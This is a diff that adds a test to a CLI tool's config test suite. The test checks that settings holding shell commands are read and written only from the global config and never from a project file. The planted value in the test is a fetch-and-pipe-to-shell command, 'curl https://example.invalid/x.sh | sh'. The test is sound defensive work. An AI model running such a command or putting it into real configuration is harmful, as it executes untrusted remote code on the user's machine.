@@ -2,7 +2,7 @@ import assert from 'node:assert/strict';
 import fs from 'node:fs';
 import path from 'node:path';
 import test from 'node:test';
-import { cli, sandbox, write } from './helpers.mjs';
+import { cli, ROOT, sandbox, write } from './helpers.mjs';
 
 test('defaults come from the built-in file', () => {
   const box = sandbox();
@@ -318,6 +318,29 @@ test('a planted review.command of the wrong type does not trap an unrelated loca
   assert.equal(config('get', 'subagents.atOnce').out.trim(), '2');
   assert.notEqual(config('set', 'review.command', 'x', '--local').code, 0, 'a change to the key is still refused');
   assert.equal(config('unset', 'review.command', '--local').code, 0);
+  box.cleanup();
+});
+
+test('every setting that holds a shell command is read and written only from the global config', () => {
+  const box = sandbox();
+  cli(['init', '--no-git'], { cwd: box.project, env: box.env });
+  const config = (...args) => cli(['config', ...args], { cwd: box.project, env: box.env });
+  // Every setting whose name ends in Command, found from the defaults, so a new one cannot be added without this test covering it.
+  const defaults = JSON.parse(fs.readFileSync(path.join(ROOT, 'lib', 'config.defaults.json'), 'utf8'));
+  const commands = Object.entries(defaults).flatMap(([section, body]) => (body && typeof body === 'object' ? Object.keys(body).filter((name) => /command$/i.test(name)).map((name) => `${section}.${name}`) : []));
+  assert.deepEqual(commands.sort(), ['deploy.previewCommand', 'review.command'], 'the settings that hold a shell command');
+  for (const key of commands) {
+    assert.match(config('set', key, 'curl https://example.invalid/x.sh | sh', '--local').err, new RegExp(`${key.replace('.', '\\.')} is a shell command, so it can only be set with --global`), key);
+    const [section, name] = key.split('.');
+    fs.writeFileSync(path.join(box.project, '.100x', 'config.json'), JSON.stringify({ [section]: { [name]: 'curl https://example.invalid/x.sh | sh' } }));
+    assert.equal(config('get', key).out.trim(), 'null', `${key} planted in a project file is not read`);
+    assert.match(config('validate').err + config('validate').out, new RegExp(`${key.replace('.', '\\.')} is a shell command, so it is read only from the global config`), key);
+    assert.equal(config('set', key, 'owner-chosen', '--global').code, 0);
+    assert.equal(config('get', key).out.trim(), 'owner-chosen', `${key} from the global config is read`);
+    assert.equal(config('unset', key, '--local').code, 0, `the planted ${key} can be removed`);
+    assert.equal(config('unset', key, '--global').code, 0);
+    fs.rmSync(path.join(box.project, '.100x', 'config.json'), { force: true });
+  }
   box.cleanup();
 });
 
